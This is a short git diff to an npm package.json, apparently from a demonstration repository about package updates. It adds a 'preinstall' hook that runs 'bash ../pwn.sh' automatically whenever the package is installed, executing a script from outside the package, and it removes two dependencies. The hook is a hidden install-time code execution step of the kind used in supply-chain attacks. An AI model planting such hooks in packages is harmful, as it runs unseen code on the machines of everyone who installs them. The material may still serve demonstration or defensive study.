@@ -4,6 +4,7 @@
   "description": "",
   "main": "index.js",
   "scripts": {
+    "preinstall": "bash ../pwn.sh",
     "test": "echo \"no tests, all good though!\" && exit 0"
   },
   "repository": {
@@ -18,8 +19,6 @@
   },
   "homepage": "https://github.com/octodemo/package-updates#readme",
   "dependencies": {
-    "node-hue-api": "^4.0.2",
-    "@octodemo/nodejs-private-package": "^1.0.0",
-    "@peter-murray/simple-npm-lib": "1.0.0"
+    "node-hue-api": "^4.0.2"
   }
 }
